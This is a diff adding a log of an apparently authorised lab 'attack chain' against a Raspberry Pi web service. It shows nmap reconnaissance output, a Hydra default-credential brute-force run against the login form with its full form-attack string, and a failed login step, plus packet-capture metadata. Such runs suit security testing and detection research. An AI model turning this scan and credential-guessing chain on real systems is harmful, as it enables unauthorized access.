@@ -1,0 +1,33 @@
+Warning: Permanently added '192.168.100.123' (ED25519) to the list of known hosts.
+SUITE_START=2026-12-03T02:32:58.987Z
+== IIoT baseline attack chain ==
+ target : http://192.168.100.236:8080
+ recon  : runs/recon/sa-c5-5-20261203T023252Z
+ attack : runs/attack/sa-c5-5-20261203T023252Z
+ NOTE   : authorized lab only; no persistence, no other hosts.
+[1/5] recon (nmap)
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-12-03 09:32 WIB
+Nmap scan report for raspberrypi.local (192.168.100.236)
+Host is up (0.0047s latency).
+
+PORT     STATE SERVICE VERSION
+8080/tcp open  http    Werkzeug httpd 3.1.3 (Python 3.13.5)
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 6.55 seconds
+[2/5] fingerprint / headers
+[3/5] default credentials (hydra)
+Hydra v9.8dev (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-03 09:33:05
+[DATA] max 14 tasks per 1 server, overall 14 tasks, 14 login tries (l:2/p:7), ~1 try per task
+[DATA] attacking http-post-form://192.168.100.236:8080/login:username=^USER^&password=^PASS^:1=:F=Username atau password salah
+1 of 1 target completed, 0 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-03 09:33:06
+[4/5] authenticated access (admin)
+FAILED: no session cookie; stopping attack chain
+== result: FAILED ==
+SUITE_END=2026-12-03T02:33:06.591Z
+SUITE_RC=1
+pcap_start=1796265178.455 iface=wlan0 host=192.168.100.236 port=8080 out=/home/ftxslyr_/attack/runs/pcap/sa-c5-5-20261203T023252Z.pcap
+pcap_stop=1796265187.231 packets=569 bytes=84478 out=/home/ftxslyr_/attack/runs/pcap/sa-c5-5-20261203T023252Z.pcap
